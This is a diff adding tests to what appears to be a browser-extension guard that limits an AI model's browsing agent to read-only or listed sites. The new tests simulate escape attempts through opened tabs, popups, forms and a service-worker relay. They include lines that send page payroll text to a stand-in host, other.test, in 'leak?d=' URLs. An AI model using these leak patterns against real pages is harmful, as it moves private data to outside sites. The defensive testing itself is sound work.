@@ -11,12 +11,16 @@ import { serve } from "./site.mjs";
 const PORT = 8137;
 const MAIL = `http://mail.test:${PORT}/`;
 const OTHER = `http://other.test:${PORT}/`;
+const SW = `http://sw.test:${PORT}/`; // a site with a service worker (needs a secure origin)
 const SETTLE = 1200; // longer than the guard's poll
 
 const { server, posts, hits } = await serve(PORT);
 const botrbac = botrbacHome();
 botrbac.role(["*"]);
-const { guard, agent, close } = await launch({ link: botrbac.link });
+const { guard, agent, close } = await launch({
+  link: botrbac.link,
+  flags: [`--unsafely-treat-insecure-origin-as-secure=http://sw.test:${PORT}`],
+});
 const A = (name, ...args) => agent.call((n, a) => self.agent[n](...a), name, args);
 // `guarded`, `rules`, `status` and `refresh` are the worker's own.
 const taken = () => guard.call(() => [...guarded.keys()]);
@@ -28,6 +32,32 @@ async function role(patterns) {
   botrbac.role(patterns);
   await guard.call(() => refresh());
 }
+// What a page does when the assistant clicks something on it: script with a user gesture,
+// so the browser lets it open tabs and windows.
+const gesture = (tab, expression) =>
+  agent.call(
+    async (id, e) => (await chrome.debugger.sendCommand({ tabId: id }, "Runtime.evaluate", { expression: e, awaitPromise: true, returnByValue: true, userGesture: true })).result.value,
+    tab,
+    expression,
+  );
+// The same for a function, with its arguments passed as values (Runtime.callFunctionOn), so
+// no value is spliced into script text.
+const gestureWith = (tab, func, ...args) =>
+  agent.call(
+    async (id, f, a) => {
+      const target = { tabId: id };
+      const page = await chrome.debugger.sendCommand(target, "Runtime.evaluate", { expression: "globalThis" });
+      const out = await chrome.debugger.sendCommand(target, "Runtime.callFunctionOn", { objectId: page.result.objectId, functionDeclaration: f, arguments: a.map((value) => ({ value })), awaitPromise: true, returnByValue: true, userGesture: true });
+      if (out.exceptionDetails) throw new Error(out.exceptionDetails.exception?.description || out.exceptionDetails.text);
+      return out.result.value;
+    },
+    tab,
+    String(func),
+    args,
+  );
+const tabs = () => agent.call(async () => (await chrome.tabs.query({})).map((t) => t.id));
+const read = (tab, func) => agent.call(async (id, f) => (await chrome.scripting.executeScript({ target: { tabId: id }, func: new Function(`return (${f})()`) }))[0].result, tab, String(func));
+const held = () => guard.call(() => [...guarded].filter(([, e]) => !e.pending).map(([id, e]) => ({ id, opener: e.opener })));
 const post = (tab) => A("run", tab, "fetch('/send',{method:'POST'}).then(r=>r.text()).catch(()=>'blocked')");
 let failed = 0;
 async function step(name, fn) {
@@ -191,6 +221,136 @@ try {
     for (const kind of ["taken", "released", "blocked-write", "blocked-site", "outside"]) {
       assert.ok(seen.has(kind), `no ${kind} line`);
     }
+  });
+
+  // ---- tabs a page in the assistant's tab opens ----------------------------------------
+  await role(["*", "site-read/mail.test"]);
+  await agent.call((id, url) => chrome.tabs.update(id, { url }), tab, MAIL); // off the blocked page
+  await sleep(SETTLE);
+  await A("attach", tab);
+  await sleep(SETTLE);
+  const before = new Set(await tabs());
+  await step("look only: a tab the page opens is held too, and cannot be used to send", async () => {
+    posts.length = 0;
+    // Same site, so the page can run code in the new tab (window.open hands it over).
+    const out = await gesture(
+      tab,
+      "new Promise((ok) => { const w = window.open('/'); w.addEventListener('load', () => w.fetch('/send', { method: 'POST', body: 'x' }).then((r) => r.text()).then(ok, () => ok('blocked'))); })",
+    );
+    assert.equal(out, "blocked");
+    // ...and right away, while the new tab is still empty.
+    const early = await gesture(tab, "window.open('/').fetch('/send', { method: 'POST', body: 'x' }).then((r) => r.text(), () => 'blocked')");
+    assert.equal(early, "blocked");
+    for (const how of [
+      "window.open('/', '_blank', 'noopener')",
+      "window.open('/', 'w', 'popup,width=400,height=400')",
+      "(() => { const f = document.createElement('form'); f.method = 'post'; f.action = '/send'; f.target = '_blank'; document.body.append(f); f.submit(); })()",
+    ]) await gesture(tab, `void ${how}`);
+    await sleep(SETTLE);
+    assert.deepEqual(posts, []);
+  });
+  let child;
+  await step("...it carries the look-only bar, and the popup says where it came from", async () => {
+    const opened = (await held()).filter((h) => h.opener === tab);
+    assert.ok(opened.length >= 4, JSON.stringify(opened));
+    child = opened[0].id;
+    assert.equal(await hasBar(child), true);
+  });
+  await A("detach", tab);
+  await sleep(SETTLE);
+  await step("...and is let go with the assistant's tab", async () => {
+    assert.deepEqual(await held(), []);
+    posts.length = 0;
+    await agent.call((id) => chrome.scripting.executeScript({ target: { tabId: id }, world: "MAIN", func: () => sendReply() }), child);
+    await sleep(500);
+    assert.deepEqual(posts, [`mail.test:${PORT}/send`]);
+  });
+  const close_ = async () => {
+    for (const id of await tabs()) if (!before.has(id)) await agent.call((i) => chrome.tabs.remove(i), id);
+  };
+  await close_();
+  await step("look only: a tab the page opened just before the assistant's tab was noticed is held too", async () => {
+    // Opened in the same moment the assistant takes the tab, before the guard's next look.
+    await A("attach", tab);
+    await gesture(tab, "void window.open('/')");
+    await sleep(SETTLE);
+    const opened = (await held()).filter((h) => h.opener === tab);
+    assert.equal(opened.length, 1, JSON.stringify(await held()));
+    posts.length = 0;
+    await agent.call((id) => chrome.scripting.executeScript({ target: { tabId: id }, world: "MAIN", func: () => sendReply() }), opened[0].id);
+    await sleep(500);
+    assert.deepEqual(posts, []);
+  });
+  await A("detach", tab);
+  await sleep(SETTLE);
+  await close_();
+
+  await role(["*", "site/mail.test"]);
+  await A("attach", tab);
+  await sleep(SETTLE);
+  await step("only these sites: a new tab cannot carry the page to another site", async () => {
+    hits.length = 0;
+    await gestureWith(tab, (to) => void window.open(to + "leak?d=" + encodeURIComponent(document.querySelector("#payroll").innerText)), OTHER);
+    await gestureWith(tab, (to) => void window.open(to + "leak2?d=" + encodeURIComponent(document.querySelector("#payroll").innerText), "_blank", "noopener"), OTHER);
+    await gestureWith(tab, (to) => void window.open(to + "leak3?d=" + encodeURIComponent(document.querySelector("#payroll").innerText), "p", "popup"), OTHER);
+    await gestureWith(tab, (to) => {
+      const a = document.createElement("a");
+      a.href = to + "leak4?d=" + encodeURIComponent(document.querySelector("#payroll").innerText);
+      a.target = "_blank";
+      document.body.append(a);
+      a.click();
+    }, OTHER);
+    await sleep(SETTLE);
+    assert.deepEqual(hits.filter((h) => h.includes("other.test")), [], "something reached the other site");
+  });
+  await close_();
+  await step("only these sites: a tab the person opens meanwhile is not held", async () => {
+    // As from a bookmark or the address bar: no page asked for it. Chrome holds every new
+    // tab until it is known who opened it, and loads it again once it is.
+    const mine = await A("open", OTHER + "mine");
+    await sleep(SETTLE);
+    assert.equal(await read(mine, () => location.href), OTHER + "mine");
+    assert.equal(await read(mine, () => document.title), "Inbox · Example Mail");
+    assert.deepEqual((await held()).map((h) => h.id), [tab]);
+  });
+  await A("detach", tab);
+  await sleep(SETTLE);
+  await close_();
+
+  // ---- a site's own service worker -----------------------------------------------------
+  await role(["*", "site-read/sw.test"]);
+  const site = await A("open", SW + "with-worker");
+  await sleep(SETTLE);
+  await A("attach", site);
+  await sleep(SETTLE);
+  await A("goto", site, SW); // now the worker has the page
+  await sleep(SETTLE);
+  await step("look only: a POST the site's service worker sends on is blocked", async () => {
+    assert.equal(await A("run", site, "Boolean(navigator.serviceWorker.controller)"), true);
+    posts.length = 0;
+    assert.equal(await post(site), "blocked");
+    await sleep(300);
+    assert.deepEqual(posts, []);
+  });
+  await role(["*", "site/sw.test"]);
+  await sleep(600);
+  await step("only these sites: the site's service worker cannot send to another site", async () => {
+    hits.length = 0;
+    assert.equal(await A("run", site, `fetch('/relay?to=' + encodeURIComponent(${JSON.stringify(OTHER)} + 'w')).then((r) => r.text())`), "blocked");
+    await sleep(300);
+    assert.deepEqual(hits.filter((h) => h.includes("other.test")), []);
+  });
+  await A("detach", site);
+  await sleep(SETTLE);
+  await step("...and when the assistant leaves, the worker works for the person again", async () => {
+    posts.length = 0;
+    const sent = await agent.call(
+      async (id) => (await chrome.scripting.executeScript({ target: { tabId: id }, world: "MAIN", func: () => fetch("/send", { method: "POST" }).then((r) => r.text(), () => "blocked") }))[0].result,
+      site,
+    );
+    assert.equal(sent, "delivered");
+    assert.deepEqual(posts, [`sw.test:${PORT}/send`]);
+    assert.equal(await guard.call(async () => (await chrome.declarativeNetRequest.getSessionRules()).length), 0);
   });
 } finally {
   close();
